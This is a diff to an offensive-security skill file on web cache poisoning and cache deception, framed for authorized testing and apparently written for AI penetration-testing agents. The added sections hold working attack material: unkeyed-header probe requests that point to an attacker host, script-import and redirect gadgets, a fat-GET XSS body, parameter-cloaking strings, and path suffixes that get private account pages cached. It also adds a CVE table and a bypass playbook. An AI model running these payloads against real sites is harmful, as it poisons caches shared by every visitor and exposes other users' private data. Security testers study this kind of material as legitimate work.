@@ -1,7 +1,7 @@
 ---
 name: godmode-web-cache-poisoning
-description: "Web cache poisoning and web cache deception for authorized testing: identify unkeyed inputs (headers, cookies, query params) with Param Miner, poison shared caches via reflected unkeyed headers (X-Forwarded-Host/Scheme, X-Host), fat-GET and body-in-cache-key gaps, parameter cloaking, cache-key normalization/delimiter discrepancies, and internal cache 'entanglement' (resource import, dynamic content). Also covers web cache deception (path/delimiter confusion to cache victims' private pages) per PortSwigger 'Gotta cache 'em all'. Load when the target is behind a CDN/cache (Age/X-Cache/CF-Cache-Status headers), when a reflected header could be cached, or when private responses might be cached under an attacker-chosen key."
-version: "1.0.0"
+description: "Web cache poisoning and web cache deception for authorized testing: identify unkeyed inputs (headers, cookies, query params) with Param Miner, poison shared caches via reflected unkeyed headers (X-Forwarded-Host/Scheme, X-Host), fat-GET and body-in-cache-key gaps, malformed Cache-Control framework bugs, parameter cloaking, cache-key normalization/delimiter discrepancies, and internal cache 'entanglement' (resource import, dynamic content). Also covers web cache deception (path/delimiter confusion to cache victims' private pages) per PortSwigger 'Gotta cache 'em all'. Load when the target is behind a CDN/cache (Age/X-Cache/CF-Cache-Status headers), when a reflected header could be cached, or when private responses might be cached under an attacker-chosen key. Companion arsenal.md (unkeyed-input + gadget set) and bypasses.md (cache-key discrepancy tree)."
+version: "1.1.0"
 last_verified: "2026-12-25"
 category: web
 surface: "Web application behind a CDN / shared cache"
@@ -77,6 +77,10 @@ sources:
   - title: "OWASP WSTG — Testing for HTTP Incoming/Caching issues"
     url: "https://owasp.org/www-project-web-security-testing-guide/"
     kind: standard
+  - title: "NVD — CVE-2024-46982 (Next.js cache poisoning via malformed cache headers)"
+    url: "https://nvd.nist.gov/vuln/detail/CVE-2024-46982"
+    date: "2024-09"
+    kind: cve
 ---
 
 # Web Cache Poisoning & Deception — Offensive Testing Methodology
@@ -205,6 +209,46 @@ Beyond the HTTP cache: resource-import caches, fragment caches, and key-normaliz
 
 ---
 
+## Payload Arsenal
+
+Curated unkeyed-input probes and poisoning gadgets. The **full set** — the exhaustive unkeyed header/cookie/param list, every gadget class (reflected-host → script/redirect, DoS via oversized/illegal values, fat-GET bodies), cache-deception path/delimiter suffixes, and malformed-`Cache-Control` framework bugs — is in [`arsenal.md`](arsenal.md). **Always cache-bust (`?cb=UNIQUE`) and prove on a self-created key.**
+
+```http
+# Unkeyed-header poisoning probe set (one per request, with a fresh cache-buster):
+GET /en?cb=UNIQUE HTTP/1.1
+Host: target.example
+X-Forwarded-Host: evil.attacker.tld
+X-Forwarded-Scheme: http
+X-Forwarded-Proto: http
+X-Host: evil.attacker.tld
+X-Forwarded-Server: evil.attacker.tld
+X-Original-URL: /admin
+X-Rewrite-URL: /admin
+```
+
+```text
+# Gadget outcomes to look for in the reflected+cached response:
+<script src="//evil.attacker.tld/x.js">   <- reflected X-Forwarded-Host in a resource import  (stored XSS for all)
+Location: https://evil.attacker.tld/...    <- redirect poisoning
+<link rel=canonical href="//evil...">      <- SEO/redirect gadget
+illegal/oversized header value -> 400/500 cached -> cache DoS
+
+# Fat GET (body read by app, cache keys only the URL):
+GET /?param=benign&cb=UNIQUE   body: param=<script>alert(document.domain)</script>
+
+# Parameter cloaking (cache ignores the delimiter, app parses it):
+GET /?utm=1;callback=malicious&cb=UNIQUE
+
+# Cache deception (origin ignores the suffix, serves the private page; cache stores it):
+/account/settings/nonexistent.css       /account/settings;.css       /account/settings%0a.css
+/account/settings%2f%2e%2e%2fstatic/x.js
+
+# Confirm it CACHES (the make-or-break step):
+#   request the SAME key clean -> payload served with  X-Cache: HIT  /  Age>0
+```
+
+---
+
 ## Current Techniques & Recent CVEs
 
 | Date | Technique / research | Applies to | Notes / Source |
@@ -213,12 +257,26 @@ Beyond the HTTP cache: resource-import caches, fragment caches, and key-normaliz
 | 2020-08 | **Web cache entanglement** — internal/resource-import caches, key normalization | apps with secondary caches, dynamic content | Param Miner itself can miss unkeyed headers in some cases (PortSwigger) |
 | 2020 | **Web cache deception in the wild** — path confusion caches private pages | sites keying on extension/path pattern | USENIX "Cached and Confused" measurement study |
 | 2018-08 | **Practical cache poisoning** — unkeyed headers (`X-Forwarded-Host`, etc.), fat GET, cloaking | reverse-proxy/CDN caches | the foundational methodology (PortSwigger) |
+| 2024-09 | **CVE-2024-46982** — Next.js: a crafted request with malformed `Cache-Control` on a non-dynamic SSR route poisons the CDN cache (injects `pageProps` JSON), causing DoS and, per some reports, script execution in the site context | Next.js 13.5.1–14.2.9 (pages router) | NVD/Vercel advisory (CVSS 7.5); patch 13.5.7 / 14.2.10; no workaround |
+| 2025 | **CVE-2025-27415** — Nuxt cache poisoning (framework cache-key handling) | Nuxt (verify version range) | vendor advisory (verify) |
 
-Cache poisoning/deception is a methodology; product-specific instances get CVEs — verify any CVE/version against the vendor advisory before citing.
+Cache poisoning/deception is a methodology; product-specific instances get CVEs — verify any CVE/version against the vendor advisory before citing. The 2024–2025 framework CVEs (Next.js, Nuxt) show the modern twist: **SSR/CDN caches keyed loosely around framework-specific headers/props** — look for `Cache-Control`/`pageProps`/RSC-payload handling gaps on meta-framework targets.
 
-## WAF / Filter / Defense Bypass
+## Bypass Playbook
 
-Caches sit alongside WAFs; a poisoned entry serves past the WAF to every user (the malicious response is already stored). Delimiter/normalization confusion overlaps with `godmode-request-smuggling` (desync can inject a poisoned response into the cache) and `godmode-parameter-pollution` (cloaking). Use `godmode-waf-bypass` if the reflection payload itself is filtered before it reaches the cacheable response.
+Caches sit alongside WAFs; a poisoned entry serves past the WAF to every user (the malicious response is already stored). The **full cache-key discrepancy tree** — every way the cache key and the origin's effective input diverge (unkeyed headers, fat GET, cloaking, path/delimiter/normalization, Vary gaps, suffix/extension keying), each tied to the CDN behavior it exploits — is in [`bypasses.md`](bypasses.md).
+
+```text
+# The unifying primitive: find input the ORIGIN uses but the CACHE KEY ignores (or vice versa).
+unkeyed header reflected        X-Forwarded-Host/Scheme/Proto, X-Host, X-Original-URL
+body on a GET (fat GET)         cache keys the URL, app reads the body
+cloaked parameter               ?utm=1;evil=payload   (cache ignores ';', app parses)
+path/delimiter normalization    /x%2f%2e%2e%2fstatic/  cache sees static, origin serves /x
+suffix/extension keying         /private/page.css     cache stores by *.css, origin ignores suffix
+Vary omission                   response varies on a header the cache doesn't key
+```
+
+Delimiter/normalization confusion overlaps with `godmode-request-smuggling` (a desync can inject a poisoned response straight into the cache) and `godmode-parameter-pollution` (cloaking). Use `godmode-waf-bypass` if the reflection payload itself is filtered before it reaches the cacheable response.
 
 ## Proving Impact (Safe PoC)
 
